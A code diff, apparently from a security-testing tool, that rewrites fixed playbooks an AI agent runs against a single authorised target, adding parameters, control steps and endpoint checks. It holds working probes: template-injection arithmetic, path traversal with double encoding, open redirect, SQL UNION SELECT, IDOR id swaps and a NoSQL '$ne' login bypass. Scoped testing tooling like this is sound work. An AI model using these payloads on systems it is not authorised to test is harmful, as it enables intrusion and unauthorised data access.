@@ -5,11 +5,18 @@ anywhere: the agent that asked for it sends the requests itself, from its own ma
 against the single target it was given. The library below is fixed in this repository,
 so nothing a target answers can add a step, change an oracle or widen the scope.
 
+An oracle must be something the agent can predict for the asset in front of it. Where
+that is a constant the agent chooses, the step asks the target to echo it back, which
+works against any asset. Where it has to be the asset's own content, the playbook takes
+it as a parameter, and the defaults are the demo shop's so the showcase runs as it is.
+An oracle holding another asset's content would never match, and a step that cannot
+match reports a vulnerable asset as sound: the one failure worth designing against.
+
 Each step becomes a ReplayCheck, the same shape the retest tool hands out, so a step
 that confirms something can be saved as a finding's proof without being rewritten.
 """
 
-from dataclasses import dataclass
+from dataclasses import dataclass, field
 from urllib.parse import urlsplit
 
 from .models import ReplayCheck
@@ -18,23 +25,39 @@ from .replay import SAFE_METHODS
 
 
 @dataclass(frozen=True)
+class Param:
+    """Something the agent fills in, because only it knows the asset."""
+
+    name: str
+    describe: str
+    default: str = ""
+    marker: bool = False
+
+
+@dataclass(frozen=True)
 class Step:
-    """One request, written as what to append to an endpoint the agent picked."""
+    """One request, written as what to append to an endpoint the agent picked.
+
+    payload, body and proof may hold {name} placeholders, filled from the params.
+    """
 
     purpose: str
     payload: str
-    proof: str
     confirms: str
+    proof: str | None = None
+    status: int | None = None
     method: str = "GET"
     body: str | None = None
+    baseline: bool = False
 
-    def check(self, endpoint: str) -> ReplayCheck:
-        """The request itself, once the agent has said where to send it."""
+    def check(self, endpoint: str, values: dict[str, str]) -> ReplayCheck:
+        """The request itself, once the agent has said where to send it and with what."""
         return ReplayCheck(
             method=self.method,
-            path=endpoint + self.payload,
-            body=self.body,
-            expect_contains=self.proof,
+            path=endpoint + _fill(self.payload, values),
+            body=_fill(self.body, values),
+            expect_status=self.status,
+            expect_contains=_fill(self.proof, values),
         )
 
 
@@ -49,11 +72,20 @@ class Playbook:
     applies_to: str
     steps: tuple[Step, ...]
     stop_rules: tuple[str, ...]
+    params: tuple[Param, ...] = field(default_factory=tuple)
 
 
-# The oracles below are chosen so that a fixed route answers 200, 400 or 403 rather than
-# 404 or 5xx, which prove nothing, and so that no oracle looks like a secret: redact()
-# rewrites anything that does, and a rewritten oracle would never match again.
+def _fill(text: str | None, values: dict[str, str]) -> str | None:
+    if text is None:
+        return None
+    for name, value in values.items():
+        text = text.replace("{" + name + "}", value)
+    return text
+
+
+# Oracles are chosen so a fixed route answers 200, 400 or 403 rather than 404 or 5xx,
+# which prove nothing, and so none of them looks like a secret: redact() rewrites
+# anything that does, and a rewritten oracle would never match again.
 PLAYBOOKS: tuple[Playbook, ...] = (
     Playbook(
         name="template-injection",
@@ -61,25 +93,35 @@ PLAYBOOKS: tuple[Playbook, ...] = (
         category="ssti",
         severity="high",
         applies_to="A parameter whose value is shown back inside a page: messages, names, "
-        "greetings, gift cards, email previews. Point it at the parameter, as /card?msg=",
+        "greetings, gift cards, email previews. Aim it at the parameter, as /card?msg=",
+        params=(
+            Param(
+                "marker",
+                "A short word of your own, letters and digits, that the asset would never "
+                "print by itself. It only has to come back unchanged.",
+                default="svprobe",
+                marker=True,
+            ),
+        ),
         steps=(
             Step(
                 "See the value come back unchanged, so a later change means something.",
-                "svprobe",
-                "svprobe",
+                "{marker}",
                 "The parameter is reflected, so it is worth testing.",
+                proof="{marker}",
+                baseline=True,
             ),
             Step(
                 "Ask the template to do arithmetic that no echo could do.",
                 "%7B%7B1337*1001%7D%7D",
-                "1338337",
                 "The server evaluated the expression: the value reaches a template engine.",
+                proof="1338337",
             ),
             Step(
                 "Try the other common syntax before deciding which engine it is.",
                 "%24%7B1337*1001%7D",
-                "1338337",
                 "An expression language evaluated it, so report the syntax that worked.",
+                proof="1338337",
             ),
         ),
         stop_rules=(
@@ -95,30 +137,53 @@ PLAYBOOKS: tuple[Playbook, ...] = (
         severity="high",
         applies_to="A parameter naming a file to read, download, include or render, "
         "as /files?name=",
+        params=(
+            Param(
+                "known_file",
+                "A file name the route is meant to serve, so the control step can prove the "
+                "route works.",
+                default="logo.txt",
+            ),
+            Param("known_text", "Text that known_file contains.", default="Para Shop"),
+            Param(
+                "outside_file",
+                "A file just outside the served directory, as a relative path. Pick something "
+                "dull: a config or a readme, never a key or a password file.",
+                default="../config/shop.env",
+            ),
+            Param(
+                "outside_text",
+                "Text that outside_file contains and the served files do not. It must not "
+                "look like a secret.",
+                default="internal config",
+            ),
+        ),
         steps=(
             Step(
-                "Read a file the route is meant to serve, as the baseline.",
-                "logo.txt",
-                "Para Shop",
+                "Read a file the route is meant to serve, as the control.",
+                "{known_file}",
                 "The route serves files, so the parameter is a file name.",
+                proof="{known_text}",
+                baseline=True,
             ),
             Step(
-                "Step one directory up, the plainest form first.",
-                "..%2Fconfig%2Fshop.env",
-                "internal config",
+                "Step outside the served directory, the plainest form first.",
+                "{outside_file}",
                 "The name was not confined to its own directory.",
+                proof="{outside_text}",
             ),
             Step(
-                "Try the same thing encoded, in case only the literal dots are filtered.",
-                "..%252Fconfig%252Fshop.env",
-                "internal config",
+                "Try it encoded, in case only the literal dots are filtered.",
+                "%252E%252E%252F{outside_file}",
                 "Decoding happens after the check, so the filter can be stepped around.",
+                proof="{outside_text}",
             ),
         ),
         stop_rules=(
             "One file outside the intended directory confirms it. Do not walk the disk.",
             "Never fetch /etc/shadow, private keys or anything whose contents are a secret.",
             "A 404 proves nothing: the file may simply not be there.",
+            "If the control step fails, the route is not serving files and the run says nothing.",
         ),
     ),
     Playbook(
@@ -130,27 +195,32 @@ PLAYBOOKS: tuple[Playbook, ...] = (
         "url, back. Common right after sign-in, as /go?next=",
         steps=(
             Step(
-                "Confirm the parameter steers the redirect at all.",
+                "Send it somewhere on the site itself, as the control.",
                 "%2Faccount",
-                "/account",
-                "The destination comes from the parameter.",
+                "The parameter steers the redirect, so it is worth testing.",
+                proof="/account",
+                baseline=True,
             ),
             Step(
-                "Point it at a domain the site does not own.",
+                "Point it at a domain the site cannot own.",
                 "https%3A%2F%2Fexample.invalid%2F",
-                'href="https://example.invalid/"',
                 "An off-site address was accepted: the redirect is open.",
+                proof='href="https://example.invalid',
             ),
             Step(
                 "Try a scheme-relative address, which some checks miss.",
                 "%2F%2Fexample.invalid",
-                "//example.invalid",
                 "The host is attacker-chosen even though the value starts with a slash.",
+                proof='href="//example.invalid',
             ),
         ),
         stop_rules=(
             "Use example.invalid. It can never belong to anyone.",
-            "Do not chain this into a phishing page or a real OAuth flow.",
+            "Do not chain this into a phishing page or a real sign-in flow.",
+            "These oracles read the link in the body, which is what a saved proof can check. "
+            "Frameworks differ: some send an empty body, some word it without a link. If the "
+            "asset redirects off-site but no step matches, read the Location header yourself "
+            "and report that, saying the proof could not be saved as a replayable check.",
         ),
     ),
     Playbook(
@@ -159,30 +229,48 @@ PLAYBOOKS: tuple[Playbook, ...] = (
         category="sql-injection",
         severity="critical",
         applies_to="A parameter that search, filter or lookup results depend on, as /search?q=",
+        params=(
+            Param(
+                "marker",
+                "A short word of your own, letters and digits. The query is asked to select it "
+                "as a constant, which proves injection without reading any real data.",
+                default="svprobe",
+                marker=True,
+            ),
+        ),
         steps=(
             Step(
-                "Break the quoting and see whether the error comes from the database.",
-                "%27",
-                "SQL",
-                "The value reaches the query unquoted.",
+                "Search for your own word, as the control.",
+                "{marker}",
+                "The route answers and the parameter is a search term.",
+                status=200,
+                baseline=True,
             ),
             Step(
-                "Make the condition always true and watch the result set grow.",
-                "%27%20OR%201%3D1--",
-                "Jute bag",
-                "The condition was changed, so the value is part of the query.",
+                "Ask the query to select your own word, with one column.",
+                "%27%20UNION%20SELECT%20%27{marker}%27--%20",
+                "The query returned a constant you chose: the value is part of the statement.",
+                proof="{marker}",
             ),
             Step(
-                "Read one column from another table to show how far it reaches.",
-                "%27%20UNION%20SELECT%20email%2C%20role%20FROM%20users--",
-                "@shop.test",
-                "Data outside the intended table is readable.",
+                "The same with two columns, since the count has to match.",
+                "%27%20UNION%20SELECT%20%27{marker}%27%2CNULL--%20",
+                "The query returned a constant you chose: the value is part of the statement.",
+                proof="{marker}",
+            ),
+            Step(
+                "And with three columns.",
+                "%27%20UNION%20SELECT%20%27{marker}%27%2CNULL%2CNULL--%20",
+                "The query returned a constant you chose: the value is part of the statement.",
+                proof="{marker}",
             ),
         ),
         stop_rules=(
-            "One row from one other table is enough. Do not dump the database.",
-            "Never read a password or token column, even to prove the point.",
-            "Do not use time-based payloads that keep a connection busy.",
+            "Selecting your own word is the proof. Never read a real table to show impact.",
+            "No stacked statements, no writes, and no time-based payloads.",
+            "A broken quote often answers 500, which proves nothing on its own and is not "
+            "worth saving as a check. Note the error in the report and let a UNION step prove it.",
+            "If no step matches, say the injection was not confirmed rather than guessing.",
         ),
     ),
     Playbook(
@@ -191,24 +279,46 @@ PLAYBOOKS: tuple[Playbook, ...] = (
         category="idor",
         severity="high",
         applies_to="A path or parameter carrying one person's record, as /orders/ or /invoice?id=",
+        params=(
+            Param("id_mine", "The id of a record belonging to an account you own.", default="1"),
+            Param(
+                "text_mine",
+                "Something your own record shows, so the control step proves the route works "
+                "and your session is valid. Never a password, token or session value.",
+                default="asha@shop.test",
+            ),
+            Param(
+                "id_other",
+                "A neighbouring id. Use a second account you also own wherever you can.",
+                default="2",
+            ),
+            Param(
+                "text_other",
+                "Something that record shows and yours does not.",
+                default="ravi@shop.test",
+            ),
+        ),
         steps=(
             Step(
-                "Read the record that belongs to the tester, as the baseline.",
-                "1",
-                "asha@shop.test",
-                "The route returns a record for an id.",
+                "Read your own record, as the control.",
+                "{id_mine}",
+                "The route returns a record for an id, and your session works.",
+                proof="{text_mine}",
+                baseline=True,
             ),
             Step(
-                "Ask for the neighbouring id, which belongs to someone else.",
-                "2",
-                "ravi@shop.test",
-                "Another person's record came back with no ownership check.",
+                "Ask for the neighbouring id.",
+                "{id_other}",
+                "A record that is not yours came back with no ownership check.",
+                proof="{text_other}",
             ),
         ),
         stop_rules=(
-            "Two records are enough: the tester's own and one neighbour.",
-            "Do not enumerate the range, and do not keep what another person's record held.",
+            "Two records are enough: your own and one neighbour.",
+            "Use a second account you own. Do not read a real person's record to prove it.",
+            "Do not enumerate the range, and do not keep what the other record held.",
             "Report the ids as a pattern, never the personal data inside them.",
+            "A fix often answers 404, which counts as inconclusive rather than fixed today.",
         ),
     ),
     Playbook(
@@ -217,28 +327,49 @@ PLAYBOOKS: tuple[Playbook, ...] = (
         category="nosql-injection",
         severity="critical",
         applies_to="A JSON endpoint whose values become a query object: document-database "
-        "logins, filters and search bodies. Point it at the path, as /api/login",
+        "logins, filters and search bodies. Aim it at the path, as /api/login. Not for a "
+        "SQL-backed asset, and not demonstrated by the demo shop, which uses SQLite.",
+        params=(
+            Param(
+                "account",
+                "An account you own, named the way the endpoint expects.",
+                default="asha@shop.test",
+            ),
+            Param(
+                "refused_text",
+                "Something the answer shows when the credentials are wrong, so the control "
+                "step proves the endpoint is judging them.",
+                default="wrong email or password",
+            ),
+            Param(
+                "accepted_text",
+                "Something the answer shows only once a sign-in succeeds. Never the session "
+                "value itself.",
+                default="signed_in",
+            ),
+        ),
         steps=(
             Step(
-                "Send the normal shape first, so the refusal is the baseline.",
+                "Send the normal shape with a wrong value, as the control.",
                 "",
-                "wrong",
                 "The endpoint takes JSON and refuses a wrong value.",
+                proof="{refused_text}",
                 method="POST",
-                body='{"email": "asha@shop.test", "password": "wrong-on-purpose"}',
+                baseline=True,
+                body='{"email": "{account}", "password": "wrong-on-purpose"}',
             ),
             Step(
-                "Replace the value with an operator object instead of a string.",
+                "Send an operator object where the value belongs.",
                 "",
-                "signed_in",
-                "An operator was accepted where a value belongs: the filter can be rewritten.",
+                "An operator was accepted in place of a value: the filter can be rewritten.",
+                proof="{accepted_text}",
                 method="POST",
-                body='{"email": "asha@shop.test", "password": {"$ne": null}}',
+                body='{"email": "{account}", "password": {"$ne": null}}',
             ),
         ),
         stop_rules=(
-            "Use an account the tester owns. Never sign in as anyone else.",
-            "A true and false pair is the proof. Do not read other people's records.",
+            "Use an account you own. Never sign in as anyone else.",
+            "The control and the operator step together are the proof. Read no records.",
             "No $where loops, and no regexes walked character by character.",
         ),
     ),
@@ -260,24 +391,66 @@ def get(name: str) -> Playbook:
         raise ValueError(f"No playbook named {name!r}. There is: {', '.join(names())}.") from None
 
 
-def as_steps(playbook: Playbook, endpoint: str) -> list[dict[str, object]]:
+def settings(playbook: Playbook, given: dict[str, str] | None = None) -> dict[str, str]:
+    """What each parameter will be, taking the agent's value where it gave one."""
+    given = given or {}
+    unknown = set(given) - {param.name for param in playbook.params}
+    if unknown:
+        takes = ", ".join(param.name for param in playbook.params) or "nothing"
+        raise ValueError(
+            f"{playbook.name} has no parameter {', '.join(sorted(unknown))}. It takes: {takes}."
+        )
+    values = {}
+    for param in playbook.params:
+        value = given.get(param.name) or param.default
+        if not value:
+            raise ValueError(f"{playbook.name} needs {param.name}: {param.describe}")
+        values[param.name] = value
+    return values
+
+
+MOST_ENDPOINT = 300
+
+
+def _check_endpoint(endpoint: str) -> None:
+    r"""The endpoint comes from the agent, so hold it to the rule a saved proof is held to.
+
+    Appending to base_url is only one of the ways a client builds the address. A browser or
+    any WHATWG parser turns a backslash into a slash and strips tabs and newlines, so
+    "/\evil.example" and "/<tab>/evil.example" both become another host. Everything after a
+    "#" is never sent, which would quietly drop the payload instead of testing it.
+    """
+    if len(endpoint) > MOST_ENDPOINT:
+        raise ValueError(f"endpoint must be at most {MOST_ENDPOINT} characters")
+    if any(c.isspace() or ord(c) < 32 or ord(c) == 127 for c in endpoint):
+        raise ValueError("endpoint must hold no spaces, tabs, newlines or control characters")
+    if "\\" in endpoint or "#" in endpoint:
+        raise ValueError("endpoint must hold no backslash and no '#'")
+    parts = urlsplit(endpoint)
+    if parts.scheme or parts.netloc or not endpoint.startswith("/") or endpoint.startswith("//"):
+        # "//host" is a path by the letter and another server in practice.
+        raise ValueError("endpoint must be a path on the target, such as /search?q=")
+
+
+def as_steps(
+    playbook: Playbook, endpoint: str, given: dict[str, str] | None = None
+) -> list[dict[str, object]]:
     """The playbook as plain data, with a warning on any request that may change data.
 
     The endpoint comes from the agent, so it is held to the same rule as a saved proof:
     a path on the target and nothing else.
     """
-    parts = urlsplit(endpoint)
-    if parts.scheme or parts.netloc or not endpoint.startswith("/") or endpoint.startswith("//"):
-        # "//host" is a path by the letter and another server in practice.
-        raise ValueError("endpoint must be a path on the target, such as /search?q=")
+    _check_endpoint(endpoint)
+    values = settings(playbook, given)
     out: list[dict[str, object]] = []
     for number, step in enumerate(playbook.steps, start=1):
-        check = step.check(endpoint)
+        check = step.check(endpoint, values)
         sending: dict[str, object] = {
             "step": number,
             "purpose": step.purpose,
             "request": check.model_dump(exclude_none=True),
             "confirms": step.confirms,
+            "kind": "baseline" if step.baseline else "proof",
         }
         if check.method not in SAFE_METHODS:
             sending["warning"] = (
@@ -287,6 +460,7 @@ def as_steps(playbook: Playbook, endpoint: str) -> list[dict[str, object]]:
     return out
 
 
-def oracle_survives_redaction(step: Step) -> bool:
+def oracle_survives_redaction(step: Step, values: dict[str, str]) -> bool:
     """Whether a step's oracle would still match after redact() runs on a saved proof."""
-    return redact(step.proof) == step.proof
+    proof = _fill(step.proof, values)
+    return proof is None or redact(proof) == proof
